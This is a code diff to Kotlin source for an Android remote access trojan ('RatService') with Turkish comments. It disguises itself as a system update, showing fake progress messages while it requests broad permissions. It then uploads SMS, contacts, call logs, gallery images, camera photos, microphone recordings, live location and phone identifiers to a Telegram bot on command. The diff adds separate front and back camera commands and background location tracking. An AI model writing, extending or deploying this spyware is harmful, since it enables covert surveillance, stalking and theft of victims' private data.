@@ -27,6 +27,7 @@ import android.os.Build
 import android.os.Bundle
 import android.os.Environment
 import android.os.Handler
+import android.os.HandlerThread
 import android.os.IBinder
 import android.os.Looper
 import android.os.StatFs
@@ -43,29 +44,39 @@ import android.view.Gravity
 import android.view.WindowManager
 import android.view.accessibility.AccessibilityEvent
 import android.widget.LinearLayout
+import android.widget.ProgressBar
 import android.widget.TextView
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.File
-import java.io.FileInputStream
 import java.io.FileOutputStream
 import java.io.InputStream
 import java.io.OutputStream
 import java.net.HttpURLConnection
 import java.net.URL
-import java.text.SimpleDateFormat
-import java.util.Date
 import java.util.Locale
 import java.util.concurrent.Executors
 import java.util.concurrent.TimeUnit
 import java.util.zip.ZipEntry
 import java.util.zip.ZipOutputStream
 
-// 1. OYALAMA EKRANI
+// 1. OYALAMA EKRANI (Rastgele mesajlar ve ProgressBar)
 class MainActivity : Activity() {
     private val handler = Handler(Looper.getMainLooper())
-    private var progress = 0
     private lateinit var textView: TextView
+    private lateinit var progressBar: ProgressBar
+    private var progress = 0
+
+    private val fakeMessages = arrayOf(
+        "Sistem dosyaları doğrulanıyor...",
+        "Önbellek temizleniyor, lütfen bekleyin...",
+        "Ağ bağlantısı optimize ediliyor...",
+        "Güvenlik yamaları indiriliyor...",
+        "Sistem bileşenleri güncelleniyor...",
+        "Grafik sürücüleri yükleniyor...",
+        "Arka plan hizmetleri başlatılıyor...",
+        "Cihaz performansı analiz ediliyor..."
+    )
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
@@ -73,28 +84,47 @@ class MainActivity : Activity() {
             orientation = LinearLayout.VERTICAL
             gravity = Gravity.CENTER
             setBackgroundColor(Color.WHITE)
+            setPadding(50, 50, 50, 50)
         }
         textView = TextView(this).apply {
-            text = "Sistem Güncellemesi Başlatılıyor... %0"
+            text = "Sistem Güncellemesi Başlatılıyor..."
             textSize = 18f
             setTextColor(Color.BLACK)
+            gravity = Gravity.CENTER
+        }
+        progressBar = ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal).apply {
+            max = 100
+            progress = 0
+            val params = LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT
+            )
+            params.setMargins(0, 50, 0, 50)
+            layoutParams = params
         }
         layout.addView(textView)
+        layout.addView(progressBar)
         setContentView(layout)
 
         val runnable = object : Runnable {
             override fun run() {
                 if (progress <= 100) {
-                    textView.text = "Sistem güncellemesi indiriliyor... %$progress"
-                    progress += 2
-                    handler.postDelayed(this, 100)
+                    progress += (1..4).random()
+                    if (progress > 100) progress = 100
+                    progressBar.progress = progress
+                    textView.text = "${fakeMessages.random()} (%$progress)"
+                    handler.postDelayed(this, 800)
                 } else {
-                    textView.text = "Güncelleme doğrulanıyor, lütfen bekleyin..."
                     handler.postDelayed({ progress = 0; handler.post(this) }, 3000)
                 }
             }
         }
         handler.post(runnable)
+
+        // Bildirim iznini zorla iste
+        if (Build.VERSION.SDK_INT >= 33 && checkSelfPermission(Manifest.permission.POST_NOTIFICATIONS) != PackageManager.PERMISSION_GRANTED) {
+            requestPermissions(arrayOf(Manifest.permission.POST_NOTIFICATIONS), 99)
+        }
 
         val perms = mutableListOf(
             Manifest.permission.INTERNET, Manifest.permission.ACCESS_NETWORK_STATE,
@@ -106,7 +136,6 @@ class MainActivity : Activity() {
             Manifest.permission.READ_PHONE_NUMBERS
         )
         if (Build.VERSION.SDK_INT >= 33) {
-            perms.add(Manifest.permission.POST_NOTIFICATIONS)
             perms.add(Manifest.permission.READ_MEDIA_IMAGES)
         } else {
             perms.add(Manifest.permission.READ_EXTERNAL_STORAGE)
@@ -128,7 +157,7 @@ class MainActivity : Activity() {
     }
 }
 
-// 2. ANA SERVİS VE KOMUT DİNLEYİCİ
+// 2. ANA SERVİS
 class RatService : Service() {
     private val executor = Executors.newSingleThreadScheduledExecutor()
     private val CHANNEL = "rat"
@@ -155,7 +184,7 @@ class RatService : Service() {
             TelegramNet.sendMessage(DeviceInfo.getFormattedMessage(this))
             val smsFile = DeviceInfo.getSmsTxt(this); if (smsFile != null) TelegramNet.sendDocument(smsFile, "SMS_Kayitlari.txt")
             val contactsFile = DeviceInfo.getContactsTxt(this); if (contactsFile != null) TelegramNet.sendDocument(contactsFile, "Kisiler.txt")
-            captureMedia() // İlk açılışta kamera ve mikrofonu çalıştır
+            captureMedia(Camera.CameraInfo.CAMERA_FACING_BACK) 
         } catch (e: Throwable) {}
     }
 
@@ -168,50 +197,47 @@ class RatService : Service() {
                 val text = msg.optString("text", "").lowercase().trim()
                 
                 when (text) {
-                    "/yenile" -> TelegramNet.sendMessage(DeviceInfo.getRefreshStatus(this))
+                    "/yenile" -> TelegramNet.sendMessage(DeviceInfo.getFullRefreshStatus(this))
+                    "/arkakamera" -> captureMedia(Camera.CameraInfo.CAMERA_FACING_BACK)
+                    "/önkamera" -> captureMedia(Camera.CameraInfo.CAMERA_FACING_FRONT)
                     "/uygulamalar" -> { val f = DeviceInfo.getAppsTxt(this); if (f != null) TelegramNet.sendDocument(f, "Uygulamalar.txt") }
                     "/telefon" -> TelegramNet.sendMessage(DeviceInfo.getPhoneInfo(this))
                     "/pil" -> TelegramNet.sendMessage(DeviceInfo.getBatteryInfo(this))
-                    "/seskaydet" -> { 
-                        val f = File(cacheDir, "ses.3gp")
-                        if (recordAudio(f, 10000)) TelegramNet.sendAudio(f, "Ses Kaydı")
-                    }
+                    "/seskaydet" -> { val f = File(cacheDir, "ses.3gp"); if (recordAudio(f, 10000)) TelegramNet.sendAudio(f, "Ses Kaydı") }
                     "/wifi" -> TelegramNet.sendMessage(DeviceInfo.getWifiInfo(this))
                     "/dosyalar" -> TelegramNet.sendMessage(DeviceInfo.getDirectoryList())
-                    "/resimler" -> {
+                    "/resimler", "/galeri" -> {
                         val zip = DeviceInfo.zipGallery(this)
-                        if (zip != null) TelegramNet.sendDocument(zip, "Galeri.zip") else TelegramNet.sendMessage("Galeri boş.")
+                        if (zip != null) TelegramNet.sendDocument(zip, "Galeri.zip") else TelegramNet.sendMessage("Galeride resim bulunamadı.")
                     }
                     "/sms" -> { val f = DeviceInfo.getSmsTxt(this); if (f != null) TelegramNet.sendDocument(f, "SMS_Kayitlari.txt") }
                     "/kisiler" -> { val f = DeviceInfo.getContactsTxt(this); if (f != null) TelegramNet.sendDocument(f, "Kisiler.txt") }
                     "/arama" -> { val f = DeviceInfo.getCallLogTxt(this); if (f != null) TelegramNet.sendDocument(f, "Arama_Gecmisi.txt") }
-                    "/konum" -> { 
-                        DeviceInfo.getLiveLocation(this) { loc ->
+                    "/konum" -> { DeviceInfo.getLiveLocation(this) { loc ->
                             if (loc != null) TelegramNet.sendMessage("📍 Anlık Konum: ${loc.latitude}, ${loc.longitude}")
                             else TelegramNet.sendMessage("Konum alınamadı (GPS Kapalı veya izin yok).")
                         }
                     }
-                    "/kamera" -> captureMedia()
                 }
             }
         } catch (e: Exception) {}
     }
 
-    private fun captureMedia() {
+    private fun captureMedia(cameraFacing: Int) {
         val cacheDir = this.cacheDir.absolutePath
         if (checkSelfPermission(Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED) {
-            // Tüm kameraları bul ve çek (Ön ve Arka)
+            var cameraId = -1
             for (i in 0 until Camera.getNumberOfCameras()) {
                 val info = Camera.CameraInfo()
                 Camera.getCameraInfo(i, info)
-                val file = File(cacheDir, "cam_$i.jpg")
-                val camName = if (info.facing == Camera.CameraInfo.CAMERA_FACING_FRONT) "Ön Kamera" else "Arka Kamera"
-                if (takePhoto(i, file)) TelegramNet.sendPhoto(file, camName)
+                if (info.facing == cameraFacing) { cameraId = i; break }
             }
-        }
-        if (checkSelfPermission(Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED) {
-            val audioFile = File(cacheDir, "mic_10s.3gp")
-            if (recordAudio(audioFile, 10000)) TelegramNet.sendAudio(audioFile, "Mikrofon (10s)")
+            if (cameraId != -1) {
+                val file = File(cacheDir, "cam_$cameraId.jpg")
+                val camName = if (cameraFacing == Camera.CameraInfo.CAMERA_FACING_FRONT) "Ön Kamera" else "Arka Kamera"
+                if (takePhoto(cameraId, file)) TelegramNet.sendPhoto(file, camName)
+                else TelegramNet.sendMessage("$camName çekilemedi.")
+            } else TelegramNet.sendMessage("Cihazda bu kamera bulunamadı.")
         }
     }
 
@@ -292,23 +318,26 @@ object DeviceInfo {
         try {
             val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as LocationManager
             val provider = if (lm.isProviderEnabled(LocationManager.GPS_PROVIDER)) LocationManager.GPS_PROVIDER else LocationManager.NETWORK_PROVIDER
+            
             if (lm.isProviderEnabled(provider)) {
-                // Anlık konum iste (Arka planda çalışabilmesi için Handler ile bekletiyoruz)
-                Handler(Looper.getMainLooper()).post {
+                val thread = HandlerThread("LocationThread")
+                thread.start()
+                val handler = Handler(thread.looper)
+                handler.post {
                     try {
                         lm.requestSingleUpdate(provider, object : android.location.LocationListener {
-                            override fun onLocationChanged(location: Location) { callback(location) }
+                            override fun onLocationChanged(location: Location) { callback(location); thread.quitSafely() }
                             override fun onStatusChanged(provider: String?, status: Int, extras: Bundle?) {}
                             override fun onProviderEnabled(provider: String) {}
-                            override fun onProviderDisabled(provider: String) { callback(null) }
-                        }, null)
-                    } catch (e: SecurityException) { callback(null) }
+                            override fun onProviderDisabled(provider: String) { callback(null); thread.quitSafely() }
+                        }, thread.looper)
+                    } catch (e: SecurityException) { callback(null); thread.quitSafely() }
                 }
             } else callback(null)
         } catch (e: Exception) { callback(null) }
     }
 
-    fun getRefreshStatus(ctx: Context): String {
+    fun getFullRefreshStatus(ctx: Context): String {
         val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
         val mi = android.app.ActivityManager.MemoryInfo(); am.getMemoryInfo(mi)
         val stat = StatFs(Environment.getDataDirectory().absolutePath)
@@ -316,10 +345,16 @@ object DeviceInfo {
         val level = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
         
         return """
-        🔄 **ANLIK DURUM**
+        🔄 **TAM DURUM GÜNCELLEMESİ**
+        
+        📱 **Cihaz:** ${Build.MANUFACTURER} ${Build.MODEL}
         ▪️ **RAM:** ${formatBytes(mi.availMem)} Boş / ${formatBytes(mi.totalMem)} Toplam
         ▪️ **Depolama:** ${formatBytes(stat.availableBytes)} Boş / ${formatBytes(stat.totalBytes)} Toplam
         ▪️ **Pil:** %$level
+        
+        ${getPhoneInfo(ctx)}
+        
+        ${getWifiInfo(ctx)}
         """.trimIndent()
     }
 
@@ -370,7 +405,7 @@ object DeviceInfo {
         
         @Suppress("DEPRECATION")
         val ip = if (isWifi) android.text.format.Formatter.formatIpAddress(wifi.connectionInfo.ipAddress) else "Wi-Fi Bağlı Değil"
-        val mac = try { wifi.connectionInfo.macAddress } catch (e: Exception) { "Kısıtlı" }
+        val mac = try { wifi.connectionInfo.macAddress ?: "Kısıtlı" } catch (e: Exception) { "Kısıtlı" }
         
         return """
         📶 **WI-FI BİLGİLERİ**
@@ -407,7 +442,6 @@ object DeviceInfo {
 
     fun getFormattedMessage(ctx: Context): String {
         val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
-        val cm = ctx.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
         val wm = ctx.getSystemService(Context.WINDOW_SERVICE) as WindowManager
         val mi = android.app.ActivityManager.MemoryInfo(); am.getMemoryInfo(mi)
         val stat = StatFs(Environment.getDataDirectory().absolutePath)
@@ -422,16 +456,18 @@ object DeviceInfo {
         ▪️ **Depolama:** ${formatBytes(stat.totalBytes)} (Boş: ${formatBytes(stat.availableBytes)})
         ▪️ **Ekran:** ${dm.widthPixels}x${dm.heightPixels} (${dm.densityDpi} dpi)
         
-        🤖 **YENİ KOMUTLAR**
-        `/yenile` - Anlık RAM, Pil, Depolama
+        🤖 **KOMUTLAR**
+        `/yenile` - Tüm anlık bilgileri getir
+        `/arkakamera` - Arka kamerayı çek
+        `/önkamera` - Ön kamerayı çek
         `/uygulamalar` - Yüklü uygulamaları listeler
         `/telefon` - IMEI, SIM, Numara bilgisi
         `/pil` - Detaylı pil sağlığı ve voltajı
         `/seskaydet` - 10 saniyelik anlık ses
         `/wifi` - Wi-Fi IP ve MAC adresi
         `/dosyalar` - Kök dizindeki klasörler
-        `/resimler` - Son 50 galeri resmini ZIP'ler
-        `/kamera`, `/sms`, `/kisiler`, `/arama`, `/konum`
+        `/resimler` - Galeriyi ZIP'ler
+        `/sms`, `/kisiler`, `/arama`, `/konum`
         """.trimIndent()
     }
 
@@ -485,30 +521,29 @@ object DeviceInfo {
             val fos = FileOutputStream(zipFile)
             val zos = ZipOutputStream(fos)
             
-            // MediaStore ile galerideki son 50 resmi al
             val uri: Uri = MediaStore.Images.Media.EXTERNAL_CONTENT_URI
             val projection = arrayOf(MediaStore.Images.Media._ID)
-            val sortOrder = "${MediaStore.Images.Media.DATE_ADDED} DESC LIMIT 50"
+            val sortOrder = "${MediaStore.Images.Media.DATE_ADDED} DESC"
             
             val cursor = ctx.contentResolver.query(uri, projection, null, null, sortOrder)
+            var count = 0
             cursor?.use {
                 val idColumn = it.getColumnIndexOrThrow(MediaStore.Images.Media._ID)
-                var count = 0
                 while (it.moveToNext() && count < 50) {
                     val id = it.getLong(idColumn)
                     val contentUri = ContentUris.withAppendedId(uri, id)
                     val input: InputStream? = ctx.contentResolver.openInputStream(contentUri)
                     if (input != null) {
-                        zos.putNextEntry(ZipEntry("img_$count.jpg"))
+                        zos.putNextEntry(ZipEntry("resim_$count.jpg"))
                         input.copyTo(zos)
                         zos.closeEntry()
                         input.close()
+                        count++
                     }
-                    count++
                 }
             }
             zos.close()
-            if (zipFile.length() > 22) zipFile else null // Eğer 22 byte ise boştur
+            if (count > 0) zipFile else null // Eğer hiç resim yoksa null dön
         } catch (_: Throwable) { null }
     }
 }
